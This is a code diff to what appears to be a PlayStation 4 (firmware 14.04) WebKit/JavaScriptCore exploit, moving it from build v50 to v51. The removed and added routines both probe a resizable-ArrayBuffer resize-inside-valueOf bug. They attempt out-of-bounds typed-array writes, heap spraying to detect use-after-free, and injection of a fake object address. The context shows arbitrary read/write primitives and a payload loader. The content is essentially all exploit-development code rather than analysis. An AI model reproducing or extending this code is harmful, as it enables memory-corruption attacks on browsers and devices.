@@ -443,122 +443,111 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- RESIZABLE AB EXPLOIT (v50) ---
-    // v49: Resizable ArrayBuffer SUPPORTED! resize() works!
-    // If we resize INSIDE valueOf during TA/DV write, JSC may not re-check bounds.
-    // The write targets memory beyond current byteLength but within maxByteLength.
-    // This is CVE-2024-27820 class (resize-during-callback).
+    // --- RESIZABLE AB IN-BOUNDS WRITE VERIFY (v51) ---
+    // v50: TA writes after resize don't throw (write2ok=true, write4ok=true)
+    // but re-expansion zeros the OOB bytes so we can't observe them.
+    // DV writes DO throw (checks bounds after valueOf).
+    //
+    // KEY TEST: Write to an offset that stays IN-BOUNDS after resize.
+    // If the write lands, we can READ IT BACK. This confirms the write
+    // actually goes through (not silently dropped).
 
-    logger.info('=== Test 1: TA length after resize ===');
-    var rab1 = new ArrayBuffer(256, { maxByteLength: 1024 });
-    var ta1 = new Uint32Array(rab1);
-    logger.info('before: ta1.length=' + ta1.length + ' rab1.byteLength=' + rab1.byteLength);
-    rab1.resize(64);
-    logger.info('after resize(64): ta1.length=' + ta1.length + ' rab1.byteLength=' + rab1.byteLength);
-    rab1.resize(256);
+    // === Test A: Write at in-bounds offset during resize ===
+    logger.info('=== Test A: in-bounds write during resize ===');
+    var rabA = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var taA = new Uint32Array(rabA);
+    taA[0] = 0xAAAAAAAA;
+    taA[1] = 0xBBBBBBBB;
+    taA[15] = 0xCCCCCCCC;
+    logger.info('before: taA[0]=0x' + (taA[0]>>>0).toString(16) + ' taA[15]=0x' + (taA[15]>>>0).toString(16));
 
-    // Test 1b: Fixed-length TA on resizable AB
-    var rab1b = new ArrayBuffer(256, { maxByteLength: 1024 });
-    var ta1b = new Uint32Array(rab1b, 0, 64);
-    logger.info('fixed TA: len=' + ta1b.length);
-    rab1b.resize(64);
-    logger.info('after resize(64): fixed TA len=' + ta1b.length);
-    try { var v1b = ta1b[32]; logger.info('ta1b[32]=' + v1b); } catch(e) { logger.info('ta1b[32] err: ' + e.message); }
-    rab1b.resize(256);
+    // Write to index 0 (byte 0-3, always in bounds)
+    taA[0] = { valueOf: function() {
+      rabA.resize(64);
+      return 0x41414141;
+    }};
+    logger.info('after resize+write: taA[0]=0x' + (taA[0]>>>0).toString(16));
+    logger.info('taA.length=' + taA.length + ' rabA.byteLength=' + rabA.byteLength);
+    logger.info('taA[1]=0x' + (taA[1]>>>0).toString(16));
 
-    // === Test 2: valueOf resize during TA write ===
-    logger.info('=== Test 2: valueOf resize TA write ===');
-    var rab2 = new ArrayBuffer(256, { maxByteLength: 1024 });
-    var ta2 = new Uint32Array(rab2);
-    for (var i = 0; i < 64; i++) ta2[i] = 0xBB000000 + i;
-    logger.info('ta2[48] before=0x' + (ta2[48]>>>0).toString(16));
+    // === Test B: Write at last in-bounds index ===
+    logger.info('=== Test B: boundary write ===');
+    var rabB = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var taB = new Uint32Array(rabB);
+    for (var bi = 0; bi < 64; bi++) taB[bi] = 0xDD000000 + bi;
+    // Resize to 64 bytes = 16 uint32 elements. Index 15 = last in-bounds.
+    taB[15] = { valueOf: function() {
+      rabB.resize(64);
+      return 0x42424242;
+    }};
+    logger.info('taB[15]=0x' + (taB[15]>>>0).toString(16) + ' (expect 42424242)');
+    logger.info('taB[14]=0x' + (taB[14]>>>0).toString(16) + ' (expect DD00000E)');
+    logger.info('taB.length=' + taB.length);
 
-    var resized2 = false;
-    var evil2 = {
-      valueOf: function() {
-        rab2.resize(64);
-        resized2 = true;
-        return 0x41414141;
+    // === Test C: Write 1 past new bounds (OOB by 1 element) ===
+    logger.info('=== Test C: OOB-by-1 write ===');
+    var rabC = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var taC = new Uint32Array(rabC);
+    for (var ci = 0; ci < 64; ci++) taC[ci] = 0xEE000000 + ci;
+    // Index 16 = byte 64 = first byte PAST new 64-byte bounds
+    taC[16] = { valueOf: function() {
+      rabC.resize(64);
+      return 0x43434343;
+    }};
+    logger.info('taC.length=' + taC.length + ' rabC.byteLength=' + rabC.byteLength);
+    // Expand just past the written offset to read it back
+    rabC.resize(68); // Extend to 68 bytes = 17 uint32 elements
+    var checkC = new Uint32Array(rabC);
+    logger.info('checkC[16]=0x' + (checkC[16]>>>0).toString(16) + ' (expect 43434343 if write landed)');
+    logger.info('checkC[15]=0x' + (checkC[15]>>>0).toString(16));
+
+    // === Test D: OOB write, resize to EXACT offset to avoid zeroing ===
+    logger.info('=== Test D: resize to exact offset ===');
+    var rabD = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var taD = new Uint32Array(rabD);
+    for (var di = 0; di < 64; di++) taD[di] = 0xFF000000 + di;
+    // Write to index 20 = byte 80, then resize to 64. Byte 80 is OOB.
+    taD[20] = { valueOf: function() {
+      rabD.resize(64);
+      return 0x44444444;
+    }};
+    // Now resize to EXACTLY 84 bytes (21 uint32s), just covering byte 80-83
+    rabD.resize(84);
+    var checkD = new Uint32Array(rabD);
+    logger.info('checkD[20]=0x' + (checkD[20]>>>0).toString(16) + ' (expect 44444444)');
+    logger.info('checkD[19]=0x' + (checkD[19]>>>0).toString(16));
+    logger.info('checkD[21]=0x' + (checkD[21]>>>0).toString(16));
+
+    // === Test E: Spray after resize, check for UAF ===
+    logger.info('=== Test E: realloc check ===');
+    var rabE = new ArrayBuffer(256, { maxByteLength: 256 });
+    var taE = new Uint32Array(rabE);
+    for (var ei = 0; ei < 64; ei++) taE[ei] = 0xAA000000 + ei;
+    var eReclaims = [];
+    taE[48] = { valueOf: function() {
+      rabE.resize(64);
+      for (var ri = 0; ri < 100; ri++) {
+        var r = new ArrayBuffer(256);
+        var rv = new Uint32Array(r);
+        for (var j = 0; j < 64; j++) rv[j] = 0xBEEF0000 + ri;
+        eReclaims.push(r);
       }
-    };
-
-    var write2ok = false;
-    try {
-      ta2[48] = evil2;
-      write2ok = true;
-    } catch(e) {
-      logger.info('ta2[48] write err: ' + e.message);
-    }
-    logger.info('write2ok=' + write2ok + ' resized=' + resized2);
-    logger.info('rab2.byteLength=' + rab2.byteLength + ' ta2.length=' + ta2.length);
-
-    rab2.resize(256);
-    var check2 = new Uint32Array(rab2);
-    logger.info('after re-expand: check2[48]=0x' + (check2[48]>>>0).toString(16));
-    logger.info('check2[47]=0x' + (check2[47]>>>0).toString(16));
-
-    // === Test 3: DataView setValue + resize ===
-    logger.info('=== Test 3: DataView + resize ===');
-    var rab3 = new ArrayBuffer(256, { maxByteLength: 1024 });
-    var dv3 = new DataView(rab3);
-    dv3.setUint32(200, 0xEEEEEEEE, true);
-
-    var evil3 = {
-      valueOf: function() {
-        rab3.resize(64);
-        return 0x42424242;
+      return 0x45454545;
+    }};
+    var eCorr = 0;
+    for (var eci = 0; eci < eReclaims.length; eci++) {
+      var edv = new DataView(eReclaims[eci]);
+      var ev0 = edv.getUint32(192, true);
+      if (ev0 === 0x45454545) {
+        logger.info('*** UAF HIT at reclaim[' + eci + '] offset 192! ***');
+        eCorr = -1;
+        break;
       }
-    };
-
-    var write3ok = false;
-    try {
-      dv3.setUint32(200, evil3, true);
-      write3ok = true;
-    } catch(e) {
-      logger.info('dv3 write err: ' + e.message);
+      if (ev0 !== (0xBEEF0000 + eci)) eCorr++;
     }
-    logger.info('dv3 write3ok=' + write3ok);
-    logger.info('rab3.byteLength=' + rab3.byteLength);
+    if (eCorr >= 0) logger.info('realloc corrupted: ' + eCorr + '/' + eReclaims.length);
 
-    rab3.resize(256);
-    var check3 = new DataView(rab3);
-    logger.info('after re-expand: dv3[200]=0x' + (check3.getUint32(200, true)>>>0).toString(16));
-
-    // === Test 4: Float64Array valueOf resize for 8-byte control ===
-    logger.info('=== Test 4: Float64 valueOf resize ===');
-    var rab4 = new ArrayBuffer(256, { maxByteLength: 1024 });
-    var f64_4 = new Float64Array(rab4);
-    for (var i4 = 0; i4 < 32; i4++) f64_4[i4] = 100.0 + i4;
-
-    var fake_buf = new ArrayBuffer(8);
-    var fake_f64 = new Float64Array(fake_buf);
-    var fake_u32 = new Uint32Array(fake_buf);
-    fake_u32[0] = fake_addr.lo;
-    fake_u32[1] = fake_addr.hi;
-    var FAKE_FLOAT = fake_f64[0];
-
-    var evil4 = {
-      valueOf: function() {
-        rab4.resize(64);
-        return FAKE_FLOAT;
-      }
-    };
-
-    var write4ok = false;
-    try {
-      f64_4[16] = evil4;
-      write4ok = true;
-    } catch(e) {
-      logger.info('f64 write err: ' + e.message);
-    }
-    logger.info('f64 write4ok=' + write4ok);
-
-    rab4.resize(256);
-    var check4u = new Uint32Array(rab4);
-    logger.info('after re-expand: [32]=0x' + (check4u[32]>>>0).toString(16) + ' [33]=0x' + (check4u[33]>>>0).toString(16));
-    logger.info('expected fake_addr: lo=0x' + fake_addr.lo.toString(16) + ' hi=0x' + fake_addr.hi.toString(16));
-
-    throw new Error('v50 resizable AB exploit test complete');
+    throw new Error('v51 resizable AB verify complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
@@ -1579,7 +1568,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v50 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v51 ===');
 
   try {
     version.init();
